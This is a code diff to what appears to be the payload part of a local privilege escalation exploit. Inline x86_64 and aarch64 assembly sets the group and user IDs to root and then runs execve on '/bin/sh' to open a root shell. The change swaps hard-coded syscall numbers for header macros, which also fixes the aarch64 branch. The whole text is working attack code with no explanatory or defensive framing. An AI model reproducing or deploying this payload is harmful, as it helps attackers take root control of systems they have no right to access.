@@ -13,6 +13,11 @@
  *   make CC=aarch64-linux-gnu-gcc
  */
 
+#include <asm/unistd.h>
+
+#define STRINGIFY_IMPL(x) #x
+#define STRINGIFY(x) STRINGIFY_IMPL(x)
+
 #if defined(__x86_64__)
 __asm__(
     ".text\n"
@@ -20,10 +25,10 @@ __asm__(
     ".type _start, @function\n"
     "_start:\n"
     "xor %edi, %edi\n"        /* setgid(0) */
-    "mov $106, %eax\n"
+    "mov $" STRINGIFY(__NR_setgid) ", %eax\n"
     "syscall\n"
     "xor %edi, %edi\n"        /* setuid(0) */
-    "mov $105, %eax\n"
+    "mov $" STRINGIFY(__NR_setuid) ", %eax\n"
     "syscall\n"
     "xor %edx, %edx\n"        /* envp = NULL */
     "push %rdx\n"
@@ -33,9 +38,9 @@ __asm__(
     "push %rdx\n"             /* argv[1] = NULL */
     "push %rdi\n"             /* argv[0] = "/bin/sh" */
     "mov %rsp, %rsi\n"        /* argv */
-    "mov $59, %eax\n"         /* execve */
+    "mov $" STRINGIFY(__NR_execve) ", %eax\n" /* execve */
     "syscall\n"
-    "mov $60, %eax\n"         /* exit(0) if execve fails */
+    "mov $" STRINGIFY(__NR_exit) ", %eax\n"   /* exit(0) if execve fails */
     "xor %edi, %edi\n"
     "syscall\n");
 #elif defined(__aarch64__)
@@ -45,10 +50,10 @@ __asm__(
     ".type _start, @function\n"
     "_start:\n"
     "mov x0, #0\n"            /* setgid(0) */
-    "mov x8, #106\n"
+    "mov x8, #" STRINGIFY(__NR_setgid) "\n"
     "svc #0\n"
     "mov x0, #0\n"            /* setuid(0) */
-    "mov x8, #105\n"
+    "mov x8, #" STRINGIFY(__NR_setuid) "\n"
     "svc #0\n"
     "adr x3, 2f\n"            /* x3 = "/bin/sh" */
     "str xzr, [sp, #-16]!\n"  /* argv[1] = NULL */
@@ -56,9 +61,9 @@ __asm__(
     "mov x0, x3\n"            /* path */
     "mov x1, sp\n"            /* argv */
     "mov x2, #0\n"            /* envp = NULL */
-    "mov x8, #221\n"          /* execve */
+    "mov x8, #" STRINGIFY(__NR_execve) "\n" /* execve */
     "svc #0\n"
-    "mov x8, #93\n"           /* exit(0) if execve fails */
+    "mov x8, #" STRINGIFY(__NR_exit) "\n"   /* exit(0) if execve fails */
     "svc #0\n"
     "2:\n"
     ".asciz \"/bin/sh\"\n");
